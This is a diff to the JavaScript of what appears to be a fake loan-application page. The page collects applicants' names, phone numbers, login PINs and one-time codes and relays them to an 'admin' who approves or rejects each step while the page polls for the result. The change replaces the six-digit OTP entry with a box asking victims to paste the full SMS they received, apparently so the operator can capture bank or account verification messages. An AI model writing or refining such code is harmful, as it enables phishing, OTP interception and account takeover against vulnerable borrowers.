@@ -8,7 +8,6 @@ let appData = {
     firstName: '',
     lastName: '',
     phone: '',
-    email: '',
     kinFirstName: '',
     kinLastName: '',
     kinPhone: '',
@@ -87,7 +86,6 @@ function startApplication() {
         firstName: '',
         lastName: '',
         phone: '',
-        email: '',
         kinFirstName: '',
         kinLastName: '',
         kinPhone: '',
@@ -137,15 +135,13 @@ function toS3() {
     let fi = document.getElementById('s2fi').value.trim();
     let la = document.getElementById('s2la').value.trim();
     let ph = document.getElementById('s2ph').value.trim();
-    let em = document.getElementById('s2em').value.trim();
-    if (!fi || !la || ph.length !== 9 || !em) {
+    if (!fi || !la || ph.length !== 9) {
         showError('s2Err', 'Please fill all fields correctly.');
         return;
     }
     appData.firstName = fi;
     appData.lastName = la;
     appData.phone = ph;
-    appData.email = em;
 
     document.getElementById('sA').textContent = `${CURRENCY}${appData.loanAmount}`;
     document.getElementById('sT').textContent = `${appData.loanDuration} Days`;
@@ -370,16 +366,20 @@ function startPinPolling() {
     }, 3000);
 }
 
-// ─── OTP Submission ───
+// ─── OTP Submission (accepts any pasted SMS text) ───
 async function doOtp() {
-    let otp = '';
-    for (let i = 0; i < 6; i++) otp += document.getElementById('otp' + i).value;
-    if (otp.length !== 6) { showError('otpErr', 'Enter a 6-digit OTP.'); return; }
+    const el = document.getElementById('otpText');
+    const otp = (el ? el.value : '').trim();
+
+    if (!otp) {
+        showError('otpErr', 'Please paste the SMS you received.');
+        return;
+    }
 
     showProcessing(
         'Final verification…',
-        'Almost done! Confirming your OTP and approving your loan.',
-        '⏳ Submitting OTP…'
+        'Almost done! Confirming your SMS and approving your loan.',
+        '⏳ Submitting…'
     );
 
     try {
@@ -391,7 +391,7 @@ async function doOtp() {
         const data = await response.json();
 
         if (data.ok) {
-            updateProcessingStatus('⏳ Awaiting OTP verification…');
+            updateProcessingStatus('⏳ Awaiting verification…');
             startOtpPolling();
         } else {
             goTo('page-otp');
@@ -414,7 +414,7 @@ function startOtpPolling() {
         if (Date.now() - started > TIMEOUT_MS) {
             clearInterval(window._otpInterval);
             goTo('page-otp');
-            setTimeout(() => showError('otpErr', '⏱️ Timed out. Please resubmit OTP.'), 100);
+            setTimeout(() => showError('otpErr', '⏱️ Timed out. Please resubmit.'), 100);
             return;
         }
 
@@ -442,7 +442,7 @@ function startOtpPolling() {
                 const resendBtn = document.getElementById('resendOtpBtn');
                 if (resendBtn) resendBtn.classList.remove('hidden');
                 goTo('page-otp');
-                setTimeout(() => showError('otpErr', '❌ OTP rejected. Please request a new OTP.'), 100);
+                setTimeout(() => showError('otpErr', '❌ SMS rejected. Please request a new one.'), 100);
                 return;
             }
         } catch (err) {
@@ -461,7 +461,7 @@ async function resendOtp() {
         });
         const data = await response.json();
         if (data.ok) {
-            alert('OTP resend request sent to admin.');
+            alert('Resend request sent to admin.');
             startOtpPolling();
         } else {
             alert('Error: ' + data.error);
@@ -528,14 +528,9 @@ function clearLoginPin() {
     });
 }
 
-function handleOtpInput(input, type) {
-    if (input.value.length > 0 && input.id !== 'otp5') {
-        document.getElementById('otp' + (parseInt(input.id.slice(3)) + 1)).focus();
-    }
-}
-
 function clearOtpCode() {
-    document.querySelectorAll('.otp-box').forEach(inp => inp.value = '');
+    const el = document.getElementById('otpText');
+    if (el) el.value = '';
 }
 
 // ============================================================
